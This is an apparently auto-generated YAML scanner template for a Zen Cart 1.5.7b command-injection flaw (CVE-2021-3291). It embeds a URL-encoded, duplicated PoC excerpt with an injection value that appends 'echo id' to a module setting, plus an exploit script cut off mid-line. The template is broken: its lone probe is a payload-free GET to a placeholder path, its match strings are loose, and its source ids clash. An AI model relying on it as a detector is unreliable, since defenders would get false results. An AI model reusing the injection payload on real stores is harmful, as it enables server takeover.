@@ -1,0 +1,139 @@
+Id:
+VulnIde: 'vuln-Tss-5077'
+Name: 'Zen-Cart-1.5.7b-任意命令执行（CVE-2021-3291）'
+CVEId: 'CVE-2021-3291'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/zencart/crackXXXXX/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Zen-Cart-1.5.7b-任意命令执行（CVE-2021-3291）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EZen-Cart-1.5.7b-任意命令执行（CVE-2021-3291）%3C/h1%3E
+  %3Ch1%3EZen Cart 1.5.7b 任意命令执行（CVE-2021-3291）%3C/h1%3E
+  %3Cp%3EZen Cart 1.5.7b 管理员通过检查HTML radiobox元素（在模块编辑页面内），通过插入命令来执行任意命令。%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E1-）以管理员身份登录%3C/li%3E
+  %3Cli%3E2-）获取任何模块编辑页面%3C/li%3E
+  %3Cli%3E3-）检查元素任何真实的单选框%3C/li%3E
+  %3Cli%3E4-）将true更改为true','MODULE_ORDER_TOTAL_TOTAL_STATUS'); echo id; //%3C/li%3E
+  %3Cli%3E5-）点击更新%3C/li%3E
+  %3Cli%3E6-）触发命令再次进入编辑页面%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3ECVE-2021-3291 %3Ca href="https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-3291"%3Ehttps://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-3291%3C/a%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3Ezencart_v157b_authenticated_rce_exploit.py:%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/python3
+  import mechanize as mc
+  import sys
+  import re
+  from bs4 import BeautifulSoup as bs
+  import base64 as B
+  try:
+   url = sys.argv[1]
+   assert url[-1] == "/"
+   username = sys.argv[2]
+   password = sys.argv[3]
+   com = sys.argv[4]
+  except:
+   print ("Usage: {sys.argv[0]} http://target.com/zencart/crackXXXXX/ username password command")
+   exit(1)
+  moduls = ["payment","shipping","ordertotal","plugin_manager"] # default
+  br = mc.Browser()
+  br.set_handle_robots(Fals
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6827）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106827
+  https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-3291
+  https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-3291%3C/a%3E%3C/p%3E
+  https://github.com/MucahitSaratar/zencart_auth_rce_poc
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Zen-Cart-1.5.7b-任意命令执行（CVE-2021-3291）
+    Description: |
+      【语料描述】Zen-Cart-1.5.7b-任意命令执行（CVE-2021-3291）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EZen-Cart-1.5.7b-任意命令执行（CVE-2021-3291）%3C/h1%3E
+      %3Ch1%3EZen Cart 1.5.7b 任意命令执行（CVE-2021-3291）%3C/h1%3E
+      %3Cp%3EZen Cart 1.5.7b 管理员通过检查HTML radiobox元素（在模块编辑页面内），通过插入命令来执行任意命令。%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E1-）以管理员身份登录%3C/li%3E
+      %3Cli%3E2-）获取任何模块编辑页面%3C/li%3E
+      %3Cli%3E3-）检查元素任何真实的单选框%3C/li%3E
+      %3Cli%3E4-）将true更改为true','MODULE_ORDER_TOTAL_TOTAL_STATUS'); echo id; //%3C/li%3E
+      %3Cli%3E5-）点击更新%3C/li%3E
+      %3Cli%3E6-）触发命令再次进入编辑页面%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3ECVE-2021-3291 %3Ca href="https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-3291"%3Ehttps://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-3291%3C/a%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3Ezencart_v157b_authenticated_rce_exploit.py:%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/python3
+      import mechanize as mc
+      import sys
+      import re
+      from bs4 import BeautifulSoup as bs
+      import base64 as B
+      try:
+       url = sys.argv[1]
+       assert url[-1] == "/"
+       username = sys.argv[2]
+       password = sys.argv[3]
+       com = sys.argv[4]
+      except:
+       print ("Usage: {sys.argv[0]} http://target.com/zencart/crackXXXXX/ username password command")
+       exit(1)
+      moduls = ["payment","shipping","ordertotal","plugin_manager"] # default
+      br = mc.Browser()
+      br.set_handle_robots(Fals
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6827）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6827)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6827). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
